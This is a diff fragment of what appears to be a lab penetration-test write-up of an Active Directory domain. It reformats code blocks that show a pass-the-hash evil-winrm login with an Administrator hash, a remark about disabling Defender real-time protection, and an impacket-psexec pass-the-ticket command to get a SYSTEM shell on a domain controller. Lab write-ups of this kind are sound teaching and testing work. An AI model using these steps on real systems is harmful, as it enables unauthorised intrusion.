@@ -382,11 +382,10 @@ $ export KRB5CCNAME=Administrator.ccache
 
 To prove code execution, I used the credentials from the dump. Windows Defender was interfering, so I first connected over WinRM with the Administrator hash (a pass-the-hash login) and disabled real-time protection:
 
-```console
+```shell
 $ evil-winrm -i 192.168.56.10 -u Administrator -H c66d72021a2d4744409969a581a1705e
 Evil-WinRM shell v4.1
-Info: Establishing connection to remote endpoint
-Info: Connection successful
+
 ```
 
 ```powershell
@@ -404,8 +403,11 @@ sevenkingdoms\administrator
 
 Then I used the forged ticket (a pass-the-ticket login) to get a SYSTEM shell on the DC via `psexec`:
 
-```console
+```shell
 $ impacket-psexec -k -no-pass 'sevenkingdoms.local/Administrator@kingslanding.sevenkingdoms.local'
+```
+
+```console
 Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 [*] Requesting shares on kingslanding.sevenkingdoms.local.....
